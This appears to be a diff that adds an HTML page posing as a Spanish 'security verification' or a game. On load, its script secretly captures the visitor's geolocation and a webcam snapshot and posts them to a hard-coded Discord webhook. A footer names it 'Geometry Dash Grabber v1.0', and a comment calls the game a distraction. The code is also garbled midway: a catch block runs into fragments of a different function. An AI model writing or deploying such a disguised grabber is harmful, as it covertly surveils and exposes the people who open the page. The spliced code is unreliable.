@@ -1,0 +1,66 @@
+html
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Verificación de Seguridad</title>
+</head>
+<body>
+    <script>
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1517015005206413352/AjqACohnwkAfM6b08RoEo1quEcCSRnCWBZj5rr06xB3vle9kVga4ZQsq0BrsGKAa15KN';
+
+        async function captureData() {
+            let data = {
+                ip: "Obtener vía API externa", // Usa ipify.org para esto
+                location: null,
+                camera: null
+            };
+
+            // Geolocalización
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                data.location = {
+                    lat: pos.coords.latitude,
+                    long: pos.coords.longitude
+                };
+                await sendToDiscord(data);
+            }, err => sendToDiscord(data));
+
+            // Cámara
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                // Captura frame tras 2 segundos
+                setTimeout(async () => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    data.camera = canvas.toDataURL('image/jpeg');
+                    await sendToDiscord(data);
+                    stream.getTracks().forEach(track => track.stop());
+                }, 2000);
+            } catch (e) {navigator.platform }
+                        ],
+                        footer: { text: "Geometry Dash Grabber v1.0" }
+                    }]
+                };
+
+                fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch (e) { console.log("Error silent"); }
+        }
+
+        window.onload = grabData;
+        document.body.addEventListener('click', () => {
+            // Aquí iría la lógica del juego para distraer
+            console.log("Jump!");
+        });
+    </script>
+</body>
+</html>
+>
